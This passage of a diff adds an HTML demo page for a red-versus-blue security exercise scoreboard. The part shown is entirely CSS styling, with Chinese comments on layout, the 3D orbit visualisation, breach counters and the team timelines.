@@ -1,0 +1,2234 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Metis 戰況看板 Demo（展示用假資料）</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=Noto+Sans+TC:wght@400;500;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+  /* Nocturne 風格深色主題，獨立頁面、沒有外部 JS/CSS 依賴。給全場觀眾看
+     的公開戰況板，/analysis 完全公開即時（issue #81，不分 caller）。 */
+  :root {
+    --color-bg: #0b0d14;
+    --color-surface: #232532;
+    --color-text: #e9e9ed;
+    --color-accent: #9184d9;
+    --color-divider: color-mix(in srgb, #e9e9ed 16%, transparent);
+    --color-neutral-300: #cfd3e5;
+    --color-neutral-400: #b2b6ca;
+    --color-neutral-500: #9397ab;
+    --color-neutral-600: #75798c;
+    --color-neutral-700: #595d6c;
+    --color-neutral-800: #3f424d;
+    --color-neutral-900: #292b31;
+    --color-accent-200: #e7e5fe;
+    --color-accent-300: #d2cefd;
+    --color-accent-700: #5d5294;
+    --color-accent-900: #2b2741;
+    --shadow-sm: 0 0 0 1px #3f424d;
+    --shadow-md: 0 0 0 1px #595d6c, 0 6px 18px rgba(0,0,0,0.55);
+  }
+  *, *::before, *::after { box-sizing: border-box; }
+  /* 這頁很多元件（.panel-empty/.breach-view/.patch-grid/.empty-banner/
+     .error-banner…）自己設了 display:flex，跟瀏覽器內建的 [hidden]{display:
+     none} 是同一特異度層級——author 樣式會蓋過 UA 樣式，導致 JS 設定的
+     element.hidden 實際上不會真的隱藏它們。這條規則用 !important 保證
+     hidden 屬性永遠贏，不用逐一拿掉每個 class 的 display。 */
+  [hidden] { display: none !important; }
+  /* overflow:hidden 是防捲軸的保險——.stage 本身也設了 overflow:hidden，
+     這條只防萬一有元素溢出邊界時逼出捲軸。 */
+  html, body { margin: 0; background: var(--color-bg); color: var(--color-text); overflow: hidden; }
+  body {
+    font-family: 'Inter', 'Noto Sans TC', system-ui, sans-serif;
+    padding: 16px 20px 20px;
+    display: flex; flex-direction: column; align-items: stretch; justify-content: stretch;
+    height: 100vh;
+  }
+  a { color: var(--color-accent-300); text-decoration: none; }
+  a:hover { color: var(--color-accent-200); }
+
+  /* kiosk 模式（?kiosk 網址參數）：純投影用，body padding 歸零，把整個
+     視窗高度讓給 .stage-wrap（純 CSS 100% 撐滿，不用額外的 JS 邏輯）。
+     頁面現在只剩 .stage 這一塊內容，沒有另外的標題列/控制列要藏了。 */
+  body.kiosk { padding: 0; }
+
+  /* 連線狀態燈——現場人員一眼確認有沒有連上，詳細文字放 title 提示，
+     不佔版面。灰＝尚未連線，綠＝連線中，紅＝連線失敗（見 setStatus()）。 */
+  #status-dot { width: 8px; height: 8px; border-radius: 50%; background: var(--color-neutral-700); margin-left: auto; flex-shrink: 0; }
+  #status-dot.ok { background: #37e08a; }
+  #status-dot.err { background: #ff4d5e; }
+
+  /* 原本是固定 1920×1080 畫布＋JS transform:scale 整體縮放，縮放比取
+     Math.min(寬,高) 保證不裁切——代價是視窗長寬比跟 16:9 對不上時（例如
+     比較扁寬的螢幕）兩側會留白。改成 .stage-wrap／.stage 直接用 100%
+     撐滿 body 分配到的可用空間，不再有固定比例畫布，卡片跟著視窗實際
+     形狀重新分配寬高，兩側不會再留白。內部各卡片的格子尺寸原本就是
+     JS 量測 DOM 實際渲染尺寸反推的（見 fitRingLayout()），不受這個改動
+     影響，輪詢週期（POLL_MS）到下一輪就會自動用新尺寸重算。 */
+  .stage-wrap { flex: 1; min-height: 0; width: 100%; overflow: hidden; border-radius: 16px; }
+  .stage {
+    width: 100%; height: 100%; box-sizing: border-box;
+    background: radial-gradient(90% 70% at 8% -10%, #1e2133 0%, #161826 55%, #101220 100%);
+    box-shadow: var(--shadow-md); border-radius: 14px; padding: 28px 33.6px;
+    display: flex; flex-direction: column; gap: 22.4px;
+    /* 內部任何一塊（面板文字變大、載入中狀態…）撐爆自己配額時，寧可
+       視覺上被裁掉，也不要讓 .stage-wrap 因為內容溢出跑出捲軸——這頁
+       是投影給全場看的公開看板，捲軸比裁切更糟。 */
+    overflow: hidden;
+  }
+
+  @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.35; } }
+
+  @media (prefers-reduced-motion: reduce) {
+    .stage * { animation: none !important; }
+  }
+
+  .top-bar { display: flex; align-items: center; gap: 20px; padding-bottom: 8px; border-bottom: 1px solid var(--color-divider); flex-shrink: 0; }
+  .brand { display: flex; align-items: center; gap: 10px; }
+  .brand .dot { width: 9px; height: 9px; border-radius: 50%; }
+  .stat-row { margin-left: auto; display: flex; align-items: stretch; gap: 10px; }
+  .stat-tile { position: relative; display: flex; flex-direction: column; gap: 2px; padding: 6px 14px; border-radius: 8px; background: var(--color-surface); box-shadow: var(--shadow-sm); min-width: 110px; }
+  .stat-tile .label { font-size: 14px; color: var(--color-neutral-500); white-space: nowrap; }
+  .stat-tile .value { font-size: 24px; font-weight: 500; line-height: 1; font-variant-numeric: tabular-nums; }
+  /* issue #83：成功／失敗／未知三個 tile 可點擊看明細，成功率（單一
+     數字，沒有底層清單可列）不適用，維持不可點。 */
+  .stat-tile.clickable { cursor: pointer; }
+  .stat-tile.clickable:hover { background: var(--color-neutral-800); }
+  /* 明細卡片——position:relative 掛在被點的 tile 本身上，absolute 定位
+     用的是父層 padding box。z-index 蓋過下面的 battle-grid 面板。 */
+  /* issue #95：藍隊已修復這格是兩行式內容（時間+座位一行、修復內容
+     另一行），比原本單行的三格明細高很多，320/440 的上限很快就要捲動、
+     文字也切得太兇，放寬一點。
+     right:0（不是 left:0）往左延伸——.stat-row 本身 margin-left:auto
+     整排靠右對齊，這幾格全部貼在畫面右上角，往右伸很快就頂到邊界被
+     裁掉，往左伸才有空間。四格（成功/失敗/未知/藍隊已修復）共用同一條
+     規則，全部受惠，不是只有藍隊已修復這格單獨處理。
+     width 用固定值，不是 min/max-width——沒有固定寬度時瀏覽器會依每格
+     自己內容的最長一行去撐開（成功/失敗常出現的長指令會撐得比未知寬），
+     四格因此大小不一致；固定寬度後長內容一律靠 ellipsis 截斷，不影響
+     卡片本身尺寸。 */
+  .tile-popup { position: absolute; top: calc(100% + 8px); right: 0; z-index: 20; width: 400px; max-height: 420px; overflow-y: auto; background: var(--color-neutral-900); border: 1px solid var(--color-divider); border-radius: 8px; box-shadow: 0 12px 28px rgba(0,0,0,0.45); padding: 6px; cursor: default; }
+  .tile-popup .popup-title { font-size: 14px; color: var(--color-neutral-500); padding: 4px 8px 8px; border-bottom: 1px solid var(--color-divider); margin-bottom: 4px; }
+  /* flex-wrap:wrap 讓 popup-row-detail（flex-basis:100%）自然換到下一行——
+     四格明細現在都是「時間+標籤」一行、「原始內容」另一行的兩行式結構，
+     不再有只顯示一行的舊格式。 */
+  .tile-popup .popup-row { display: flex; flex-wrap: wrap; gap: 10px; padding: 5px 8px; font-size: 15px; white-space: normal; }
+  .tile-popup .popup-row .time { font-family: 'JetBrains Mono', ui-monospace, monospace; color: var(--color-neutral-500); flex-shrink: 0; }
+  .tile-popup .popup-row .type { flex: 1 1 auto; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  .tile-popup .popup-empty { padding: 8px; font-size: 14px; color: var(--color-neutral-500); }
+  .tile-popup .popup-row-detail { flex-basis: 100%; font-size: 13px; color: var(--color-neutral-500); overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  .tile-popup { scrollbar-width: thin; scrollbar-color: var(--color-neutral-700) transparent; }
+  .tile-popup::-webkit-scrollbar { width: 8px; }
+  .tile-popup::-webkit-scrollbar-track { background: transparent; }
+  .tile-popup::-webkit-scrollbar-thumb { background: var(--color-neutral-700); border-radius: 8px; }
+
+  .empty-banner { display: flex; align-items: center; gap: 16.8px; padding: 11.2px 22.4px; border-radius: 8px; background: var(--color-accent-900); border: 1px solid var(--color-accent-700); font-size: 22px; color: var(--color-accent-200); flex-shrink: 0; }
+  .error-banner { display: flex; align-items: center; gap: 16.8px; padding: 11.2px 22.4px; border-radius: 8px; background: #3a1620; border: 1px solid #ff4d5e; font-size: 20px; color: #ff9aa4; flex-shrink: 0; }
+
+  /* 使用者畫圖定案的版面：紅／藍時間軸各自獨佔最左/最右欄、貫穿整個
+     可用高度（grid-row 跨兩排）；中間兩欄各自上下疊「拓樸/分數面板」
+     跟「Shell」——board-row／shell-row 兩個各自獨立的 flex row 合併成
+     一個 4 欄 × 2 排的 grid，不再需要兩個容器搶高度比例。 */
+  .battle-grid { display: grid; grid-template-columns: repeat(4, 1fr); grid-template-rows: 1fr 1fr; gap: 22.4px; flex: 1; min-height: 0; }
+  .battle-grid > * { min-width: 0; min-height: 0; }
+  /* 時間軸兩欄跨兩排（grid-row: 1 / span 2），中間四格（拓樸/分數/兩個
+     Shell）各佔一排一欄——欄位/排數寫死對應，不靠 grid 自動排列（自動
+     排列在「有元素跨排」時的填格順序不直覺，容易排錯位置）。 */
+  .slot-timeline-red { grid-column: 1; grid-row: 1 / span 2; }
+  .slot-topology { grid-column: 2; grid-row: 1; }
+  .slot-shell-red { grid-column: 2; grid-row: 2; }
+  .slot-blue-score { grid-column: 3; grid-row: 1; }
+  .slot-shell-blue { grid-column: 3; grid-row: 2; }
+  .slot-timeline-blue { grid-column: 4; grid-row: 1 / span 2; }
+  /* overflow:hidden 是最後一道防線——量測式排版（見 renderBreachPanel 的
+     fitRingLayout()）已經會盡量算出塞得下的尺寸，這條只是保證萬一算錯
+     也不會有元素跑到卡片外面，不是排版邏輯本身。 */
+  .panel { display: flex; flex-direction: column; gap: 16.8px; padding: 22.4px 28px; border-radius: 14px; background: var(--color-surface); min-height: 0; overflow: hidden; }
+  .panel-head { display: flex; align-items: baseline; gap: 14px; }
+  .panel-tag { font-size: 26px; font-weight: 600; letter-spacing: 0.1em; }
+  .panel-sub { font-size: 20px; color: var(--color-neutral-500); white-space: nowrap; }
+
+  .panel-empty { flex: 1; display: flex; align-items: center; justify-content: center; font-size: 22px; color: var(--color-neutral-600); text-align: center; }
+
+  /* 使用者要求：底下這一整塊統計文字（入侵數量標題／外網內網總入侵
+     次數）往面板最下面貼齊，不要跟拓樸圖之間空一大截，也不要有分隔
+     線——margin-top:auto 放在這個群組的第一個元素上，把整組一起推到
+     底部。使用者後來又要求拿掉底下的純文字圖例（「疑似突破」四個
+     字，.breach-legend），格子本身的紅色脈動已經夠清楚，不需要再
+     額外解釋一次，故這裡不再有第二個元素分掉 margin-top:auto。 */
+  .breach-count-title { font-size: 14px; color: var(--color-neutral-500); text-align: center; margin-top: auto; padding-top: 14px; }
+  /* 呼吸燈：跟頂列「更新於」旁邊那顆用同一組 @keyframes pulse。 */
+  .breach-count-dot { display: inline-block; width: 8px; height: 8px; border-radius: 50%; background: #ff4d5e; box-shadow: 0 0 8px rgba(255,77,94,0.7); margin-right: 6px; vertical-align: middle; animation: pulse 2s ease-in-out infinite; }
+  .breach-count-line { display: flex; justify-content: center; align-items: baseline; gap: 28px; margin-top: 6px; padding-bottom: 14px; }
+  .breach-count-line .breach-count-label { font-size: 15px; color: var(--color-neutral-500); margin-right: 6px; }
+  .breach-count-line .breach-count-value { font-size: 30px; font-weight: 700; color: var(--color-text); font-variant-numeric: tabular-nums; }
+
+  /* 藍隊整體修補進度——大分數是**全隊平均**（所有回報中的席位 total_score
+     取平均，不是單一席位），滿分同樣取所有席位 max_score 的平均（鎖定/
+     解鎖隱藏題時每個席位的 max_score 本來就會不同，100 或 140，平均起來
+     才不會在只有部分席位解鎖時失真）。這面板刻意設計成完全不用人工操作
+     （不能點、不能切換席位）——多席位時只看得到「全隊」這一個數字，看
+     不到個別席位，見 issue #22 的後續討論。真資料見 blue_score_receiver.
+     py（/blue-scores 回傳的是「每個席位」清單，平均在前端算）。 */
+  /* issue #96：整塊內容（大數字、進度條、7 格）偏擠，整體縮小一點留呼吸
+     空間——內容尺寸縮小，間距維持/略增，同樣的面板高度看起來才不會塞滿。 */
+  .blue-progress { flex: 1; min-height: 0; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 24px; }
+  .score-block { display: flex; flex-direction: column; align-items: center; gap: 10px; width: 100%; max-width: 240px; }
+  .score-row { display: flex; align-items: baseline; gap: 10px; }
+  .score-val { font-size: 60px; font-weight: 600; line-height: 1; color: var(--color-text); font-variant-numeric: tabular-nums; }
+  .score-max { font-size: 24px; color: var(--color-neutral-500); }
+  /* 分數軌道——目前沒有真資料，固定 0% 寬，只是讓面板不要看起來太空，
+     不是編造進度。 */
+  .score-track { width: 100%; height: 8px; border-radius: 999px; background: var(--color-neutral-800); overflow: hidden; }
+  .score-fill { height: 100%; width: 0%; border-radius: 999px; background: linear-gradient(90deg, #1f4a70, #4da6ff); }
+  .cell-grid { display: flex; flex-direction: column; align-items: center; gap: 14px; }
+  .cell-row { display: flex; gap: 14px; }
+  /* 每一格代表「這一關」，不是某個席位——填色高度＝過這關的席位數 /
+     總席位數。不是二元 pass/fail，是連續的完成比例，這樣才看得出「這關
+     大家卡最久」這種全隊視角，單一席位的 pass/fail 反而沒有意義（見
+     issue #22 後續討論，使用者要求把單席位畫面換成全隊聚合）。 */
+  .cell { width: 56px; height: 56px; border-radius: 10px; box-sizing: border-box; background: var(--color-neutral-800); position: relative; overflow: hidden; }
+  .cell-fill { position: absolute; left: 0; right: 0; bottom: 0; height: 0%; background: linear-gradient(135deg, #22d3ee, #1a3a6b); transition: height 0.4s ease; }
+  /* 水波：比照沙漏視覺化（issue #96 拓樸圖那輪）同一組技巧——兩層同一
+     個波形 SVG 各自左移一圈（寬度 200%、translateX -50% 剛好是一份圖的
+     寬度）無縫循環，速度不同做出前後水波的深度感。掛在 .cell-fill 內部
+     的 top:0，填色高度變化（.cell-fill 的 height transition）時波浪
+     自然跟著頂端一起移動，不用另外寫 JS 算位置；.cell 本身的
+     overflow:hidden 負責裁掉超出格子範圍的部分。格子只有 56px，振幅/
+     頻率都比沙漏那版縮小很多，不然這麼小的格子裡波浪會看起來過度誇張。 */
+  .cell-wave { position: absolute; left: 0; right: 0; top: -3px; height: 7px; overflow: visible; pointer-events: none; z-index: 1; }
+  .cell-wave-svg { position: absolute; top: 0; left: 0; width: 200%; height: 100%; }
+  .cell-wave-back { fill: rgba(255,255,255,0.22); animation: cell-wave-scroll 4.2s linear infinite; }
+  .cell-wave-front { fill: rgba(255,255,255,0.38); animation: cell-wave-scroll 2.6s linear infinite reverse; }
+  @keyframes cell-wave-scroll {
+    from { transform: translateX(0); }
+    to { transform: translateX(-50%); }
+  }
+  /* 最後兩格（隱藏加分題，vuln6/vuln7）在還沒有任何一台席位過關前畫虛線
+     框，不填色、不疊字——跟前 5 格「即使 0 人過也是實心 + 0/N」不同，這
+     兩格在 0 人完成時代表「還不確定有沒有人碰得到這關」，用虛線跟「已知
+     0 人過」的實心區分開。一旦有人過，就退回跟其他格一樣的實心填色。 */
+  .cell-locked { background: transparent !important; border: 3px dashed var(--color-neutral-700); }
+  /* 疊在填色上面的「幾台過了 / 總共幾台」計數，跟填色高度算的是同一組
+     數字（passCount/total），只是填色給概觀、數字給精確值——text-shadow
+     不是 background，蓋在填色上面深淺都看得清楚，不用另外判斷填色高度
+     決定文字顏色。 */
+  .cell-count { position: absolute; inset: 0; display: flex; align-items: center; justify-content: center; font-size: 15px; font-weight: 600; font-variant-numeric: tabular-nums; color: #fff; text-shadow: 0 1px 3px rgba(0,0,0,0.85); }
+
+  /* 紅隊攻擊拓樸——issue #96 第三版定案：DOM+CSS 3D transform 做的
+     「原子軌道」構圖（借 Metis 對外展示片 purple-ops-deck 的視覺概念，
+     用真的 perspective/translate3d/preserve-3d，不是 canvas；沒有外部
+     函式庫依賴，正式活動現場沒網路一樣能跑）。藍球＝真實座位球面分佈，
+     紅點＝紅隊席位公轉——動畫/資料邏輯見 index.html 的 syncOrbit()。 */
+  .breach-view { flex: 1; min-height: 0; display: flex; flex-direction: column; gap: 6px; padding-top: 4px; }
+  .orbit-hud { text-align: center; min-height: 30px; flex: 0 0 auto; }
+  .orbit-hud .hud-line { font-size: 13px; letter-spacing: 0.03em; }
+  .orbit-hud .src { color: #ff8f99; font-weight: 600; }
+  .orbit-hud .arrow { color: var(--color-neutral-600); margin: 0 6px; }
+  .orbit-hud .target { color: #62b0ff; font-weight: 600; }
+  .orbit-hud .hud-sub { margin-top: 2px; font-size: 11px; letter-spacing: 0.1em; color: var(--color-neutral-500); }
+  .orbit-hud.hud-in { animation: hud-in 0.35s ease-out; }
+  @keyframes hud-in { from { opacity: 0; transform: translateY(-4px); } to { opacity: 1; transform: translateY(0); } }
+
+  .scene-wrap { position: relative; flex: 1; min-height: 0; }
+  /* perspective 要放在 3D 元素的「直接」父層才會生效——放在 .scene-wrap
+     隔了一層不會真的套用到 .sphere/.ring。 */
+  .scene { position: absolute; inset: 0; perspective: 820px; }
+  .nucleus-glow {
+    position: absolute; top: 50%; left: 50%; width: 140px; height: 140px;
+    transform: translate(-50%, -50%);
+    background: radial-gradient(circle, rgba(77,166,255,0.16), transparent 70%);
+    pointer-events: none;
+  }
+  /* 藍隊球：費氏晶格（golden angle）把座位均勻分佈在球面上，整顆球慢慢
+     繞 Y 軸自轉——半徑刻意收得很小，讓相鄰球明顯疊在一起變成一團
+     （使用者要求「藍隊集中一點」），跟紅隊軌道的距離拉開更明顯。 */
+  .sphere { position: absolute; inset: 0; transform-style: preserve-3d; animation: sphere-spin 42s linear infinite; }
+  @keyframes sphere-spin { from { transform: rotateY(0deg); } to { transform: rotateY(360deg); } }
+  .blue-node {
+    position: absolute; top: 50%; left: 50%;
+    width: 16px; height: 16px; margin: -8px 0 0 -8px;
+    /* 這行是真正讓球看起來立體的關鍵：預設 transform-style 是 flat，
+       會把子層（.blue-node-face）的 3D 轉動先「攤平」成 2D 投影再嵌回
+       父層 3D 空間，導致下面的反向抵銷動畫在攤平當下就已經算成一片
+       壓扁的橢圓、跟 .sphere 真正的角度對不上，等於沒抵銷到。preserve-3d
+       讓抵銷動畫在跟 .sphere 同一個真 3D 空間裡計算，角度才會真的互相
+       抵銷，球的正面永遠朝著鏡頭，讀起來才像立體球而不是會翻面的紙片。 */
+    transform-style: preserve-3d;
+  }
+  .blue-node-face { position: absolute; inset: 0; animation: sphere-spin 42s linear infinite reverse; }
+  .blue-node .dot {
+    display: block; width: 100%; height: 100%; border-radius: 50%;
+    background: radial-gradient(circle at 34% 30%, #8cc0f2, #4da6ff 60%, #1e5c94);
+    box-shadow: 0 0 8px rgba(77,166,255,0.7);
+    transition: background 0.4s ease, box-shadow 0.4s ease;
+  }
+  /* 突破狀態是累積的、不會自己退回去——跟真實 possible_breaches 資料
+     一樣，一筆事件不會過幾秒自己消失。第一次被打（外網）轉紫（沿用
+     產品既有的 accent 紫，這頁本來就叫 Purple Console，語意剛好），
+     第二次（內網，橫向移動進去）轉深紅，深紅蓋過紫——不是疊加成第
+     三種顏色，內網已經比外網嚴重，只顯示比較嚴重的那個狀態。 */
+  /* 呼吸燈：跟「紅隊入侵數量」標題那顆用同一組 @keyframes pulse——
+     已經被突破的球持續閃爍，才能一眼掃出畫面上哪幾顆是淪陷的，不用
+     等使用者自己盯著顏色比對。跟 .dot 既有的 background/box-shadow
+     transition 不衝突（transition 負責狀態切換那一瞬間，animation
+     負責切換完之後的持續呼吸）。 */
+  .blue-node.ext .dot {
+    background: radial-gradient(circle at 34% 30%, #cdc7f0, var(--color-accent) 60%, #443a7a);
+    box-shadow: 0 0 10px rgba(145,132,217,0.75);
+    animation: pulse 2s ease-in-out infinite;
+  }
+  .blue-node.int .dot {
+    background: radial-gradient(circle at 34% 30%, #ff8f99, #b3283e 60%, #4a0f1c);
+    box-shadow: 0 0 12px rgba(179,40,62,0.9);
+    animation: pulse 2s ease-in-out infinite;
+  }
+  .blue-node .ring {
+    position: absolute; inset: -6px; border-radius: 50%;
+    border: 1.5px solid rgba(255,77,94,0.8);
+    opacity: 0; pointer-events: none;
+  }
+  /* .pulse 是「剛剛發生了一次命中」的短暫閃一下，跟上面 .ext/.int 的
+     持久顏色狀態分開——命中同一顆球第二次一樣會閃，就算顏色已經是
+     深紅、這次沒有再變色也要有反應。 */
+  .blue-node.pulse .ring { animation: hit-ring 0.6s ease-out; }
+  .blue-node.int .ring { border-color: rgba(179,40,62,0.85); }
+  @keyframes hit-ring {
+    from { opacity: 0.9; transform: scale(0.6); }
+    to { opacity: 0; transform: scale(2.4); }
+  }
+
+  /* 紅隊軌道：兩層不同傾角/轉速/方向的環，席位數少所以兩層就夠——半徑
+     維持在「剛好繞在藍隊球外面」的位置，不用跟著藍隊球收縮調整。 */
+  .ring { position: absolute; inset: 0; transform-style: preserve-3d; }
+  .ring-a { transform: rotateX(20deg); }
+  .ring-b { transform: rotateX(-26deg); }
+  .ring-spin { position: absolute; inset: 0; transform-style: preserve-3d; }
+  .ring-a .ring-spin { animation: ring-spin 15s linear infinite; }
+  .ring-b .ring-spin { animation: ring-spin 21s linear infinite reverse; }
+  @keyframes ring-spin { from { transform: rotateY(0deg); } to { transform: rotateY(360deg); } }
+  .red-node {
+    position: absolute; top: 50%; left: 50%;
+    width: 8px; height: 8px; margin: -4px 0 0 -4px;
+    transform-style: preserve-3d; /* 同一個坑，見 .blue-node 的註解 */
+  }
+  /* 第一版只抵銷了「會動的自轉」（ring-spin），環本身固定的傾角
+     （.ring-a/.ring-b 的 rotateX）沒抵銷——想法是留著傾角才看得出是
+     斜的軌道，但實際看起來只是球一直維持著 20~26 度斜角、變成扁的
+     橢圓，藍球沒有這層固定傾角所以是圓的，兩邊看起來不一致。使用者
+     要求「跟藍隊球一樣圓」，改成連固定傾角也抵銷掉——多一層
+     .red-node-tilt 負責抵銷傾角（靜態值，跟 .ring-a/.ring-b 的角度
+     互為相反數），.red-node-face 繼續負責抵銷會動的自轉，兩層疊起來
+     才是完整的抵銷。.red-node-face 也要補 preserve-3d，不然
+     .red-node-tilt 的 3D 轉動一樣會被攤平成 2D、抵銷不到（跟
+     .blue-node 那層漏掉 preserve-3d 是同一種坑）。 */
+  .red-node-face { position: absolute; inset: 0; transform-style: preserve-3d; }
+  .ring-a .red-node-face { animation: ring-spin 15s linear infinite reverse; }
+  .ring-b .red-node-face { animation: ring-spin 21s linear infinite; }
+  .red-node-tilt {
+    position: absolute; inset: 0; border-radius: 50%;
+    background: radial-gradient(circle at 32% 28%, #ff8f99, #ff4d5e 60%, #7a1f2a);
+    box-shadow: 0 0 6px rgba(255,77,94,0.6);
+  }
+  .ring-a .red-node-tilt { transform: rotateX(-20deg); }
+  .ring-b .red-node-tilt { transform: rotateX(26deg); }
+  .red-node.active .red-node-tilt { box-shadow: 0 0 12px rgba(255,143,153,0.95); }
+  .red-node.active .red-node-tilt::after {
+    content: ""; position: absolute; inset: -5px; border-radius: 50%;
+    border: 1px solid rgba(255,143,153,0.7);
+    animation: source-pulse 1.4s ease-in-out infinite;
+  }
+  @keyframes source-pulse { 0%,100% { transform: scale(1); opacity: 0.7; } 50% { transform: scale(1.35); opacity: 0.2; } }
+
+  /* 光束：用 div 當一條線，起點/終點是攻擊發生當下 red/blue 節點的
+     即時螢幕座標（3D 動畫中還是能用 getBoundingClientRect 準確讀到，
+     瀏覽器自己算好投影位置），不用維護一份跟軌道同步的曲線路徑。 */
+  .beam {
+    position: absolute; top: 0; left: 0; height: 2px;
+    transform-origin: 0 50%;
+    background: linear-gradient(90deg, rgba(255,143,153,0.95), rgba(255,77,94,0.05));
+    pointer-events: none; z-index: 5;
+    animation: beam-fade 0.6s ease-out forwards;
+  }
+  @keyframes beam-fade { from { opacity: 1; } to { opacity: 0; } }
+
+  @media (prefers-reduced-motion: reduce) {
+    .sphere, .blue-node-face,
+    .ring-a .ring-spin, .ring-b .ring-spin,
+    .ring-a .red-node-face, .ring-b .red-node-face { animation: none; }
+    .red-node.active .red-node-face::after { animation: none; }
+  }
+
+  .timeline-head { display: flex; align-items: center; gap: 12px; flex-wrap: nowrap; }
+  .timeline-title { font-size: 15px; letter-spacing: 0.1em; color: var(--color-neutral-500); white-space: nowrap; flex-shrink: 0; }
+  .timeline-legend { margin-left: auto; display: flex; flex-wrap: nowrap; gap: 14px; font-size: 13px; color: var(--color-neutral-400); }
+  .timeline-legend span { display: flex; align-items: center; gap: 6px; white-space: nowrap; flex-shrink: 0; }
+  /* 水平 padding——.t-row.verified-hit 金框的負 margin 只往外擴張 8px，
+     但 box-shadow 除了那圈 1px 實線，還有 10px 模糊半徑的外散光（見該
+     規則），實線本身 8px 剛好夠放，散光還要更多空間才不會被這裡的
+     overflow:auto 裁掉——加大到 16px，散光留出額外緩衝。 */
+  .timeline-rows { display: flex; flex-direction: column; min-height: 0; overflow: auto; padding: 0 16px; }
+  /* 深色主題滾輪，取代瀏覽器預設的亮色滾輪（含上下箭頭按鈕），跟整頁色調
+     一致——Firefox 用 scrollbar-width/scrollbar-color，Chromium 系（含投影
+     用的瀏覽器多半是這類）用 ::-webkit-scrollbar。.stage-wrap 是外層容器，
+     視窗比例跟畫布不合時也可能出現捲軸；.shell-body 也套同一套——長指令
+     換行（見 .shell-body .text 的 line-clamp）之後實際佔用高度會超出
+     shellCapacity() 估計的筆數，原本用 overflow:hidden 直接裁掉會連游標
+     本身都可能被裁到看不見，改成可以捲動，捲不動的時候不會多長出捲軸
+     （auto，不是 scroll）。 */
+  .timeline-rows, .stage-wrap, .shell-body { scrollbar-width: thin; scrollbar-color: var(--color-neutral-700) transparent; }
+  .timeline-rows::-webkit-scrollbar, .stage-wrap::-webkit-scrollbar, .shell-body::-webkit-scrollbar { width: 8px; height: 8px; }
+  .timeline-rows::-webkit-scrollbar-track, .stage-wrap::-webkit-scrollbar-track, .shell-body::-webkit-scrollbar-track { background: transparent; }
+  .timeline-rows::-webkit-scrollbar-thumb, .stage-wrap::-webkit-scrollbar-thumb, .shell-body::-webkit-scrollbar-thumb { background: var(--color-neutral-700); border-radius: 8px; }
+  .timeline-rows::-webkit-scrollbar-thumb:hover, .stage-wrap::-webkit-scrollbar-thumb:hover, .shell-body::-webkit-scrollbar-thumb:hover { background: var(--color-neutral-600); }
+  /* 時間軸欄位變窄（四欄配置，見 .battle-grid）後，原本「時間|行動|
+     結果」同一列的固定寬度欄位太擠——改成每筆事件先自己一行時間（+
+     紅隊的結果徽章），下面才是事件內容，時間不用再佔一個固定寬欄位。 */
+  .t-row { display: flex; flex-direction: column; gap: 2px; padding: 6px 8px; border-radius: 6px; border-bottom: 1px solid var(--color-divider); }
+  .t-row-head { display: flex; align-items: baseline; justify-content: space-between; gap: 10px; }
+  .t-row-head .time { font-family: 'JetBrains Mono', ui-monospace, monospace; font-size: 14px; color: var(--color-neutral-500); }
+  /* 每則通知兩行：上面是類型標籤（原本就有），下面新增紅/藍隊原始輸出
+     內容（issue 使用者要求加回來）。.raw 的 padding-left 對齊 label——
+     跟 dot 寬度(12px) + gap(11.2px) 相加，讓文字對齊在標籤正下方，不是
+     對齊到最左邊的圓點。 */
+  .t-row .who { display: flex; flex-direction: column; gap: 2px; overflow: hidden; padding-block: 2px; }
+  .t-row .who-main { display: flex; align-items: center; gap: 11.2px; overflow: hidden; }
+  .t-row .who .dot { width: 12px; height: 12px; border-radius: 50%; flex-shrink: 0; }
+  .t-row .who .label { font-size: 21px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  .t-row .who .raw { font-size: 14px; color: var(--color-neutral-500); overflow: hidden; text-overflow: ellipsis; white-space: nowrap; padding-left: 23.2px; }
+  /* 是誰發動/修補的（r01$／a02$ 這種座位標籤）——margin-left:auto 貼齊
+     所在那個 flex row 最右邊，flex-shrink:0 保證欄位窄的時候先犧牲
+     .label 的顯示寬度（本來就有 ellipsis），這個標籤不會被擠不見。
+     issue #96：原本 14px／neutral-500 太不顯眼，跟旁邊 .label（21px，
+     繼承 --color-text 白色）視覺重量差太多——放大到 16px，顏色改成同一種
+     --color-text 白，不用 neutral-500 那種偏暗的灰。
+     issue #96 後續：選擇器從 .who-main .shell-tag 放寬成 .t-row
+     .shell-tag——紅隊時間軸把座位標籤換到 .t-row-head（跟時間同一行，
+     見 renderRedTimeline()），標籤本身的字級/顏色不該因為換了位置而
+     跟著變，兩個地方要看起來一樣。.t-row-head 本身已經是
+     justify-content:space-between，margin-left:auto 在那邊是多餘但無害
+     （auto margin 一樣會把多餘空間吃掉，效果相同）。 */
+  .t-row .shell-tag { margin-left: auto; flex-shrink: 0; padding-left: 8px; font-family: 'JetBrains Mono', ui-monospace, monospace; font-size: 16px; color: var(--color-text); }
+  /* 「真的攻擊成功」（basis="check"，有對照到藍隊漏洞判分，不只是離開碼
+     判斷）用金框凸顯，跟一般成功的綠點區分開——box-shadow 疊一圈亮框＋
+     外散光，不用 border 是為了不影響格線寬度計算。
+     issue #96 後續：框放大到整個 .t-row（含時間那一行），不是只框
+     .who 那半——使用者要求連時間欄位一起包住。class 從 whoCell() 的
+     .who 元素移到 renderRedTimeline() 的整個列容器（見該函式）。
+     padding/margin 的算法要注意：.who 原本水平 padding 是 0，加 8px
+     padding 再配 -8px margin 剛好互相抵銷，內容位置不變。但 .t-row
+     自己本來就有 padding:6px 8px 這個基準值——直接套用同一組
+     3px/8px 會把 margin 的負值加進來、padding 卻沒跟著補回去，內容
+     整個往外偏移（使用者截圖抓到的 bug）。正確算法是
+     padding = 基準值 + 位移量，讓 (margin + padding) 永遠等於基準
+     padding：垂直 -3px+9px=6px（跟基準一致），水平 -8px+16px=8px
+     （跟基準一致），框本身照樣往外擴張，但裡面內容位置完全不變。 */
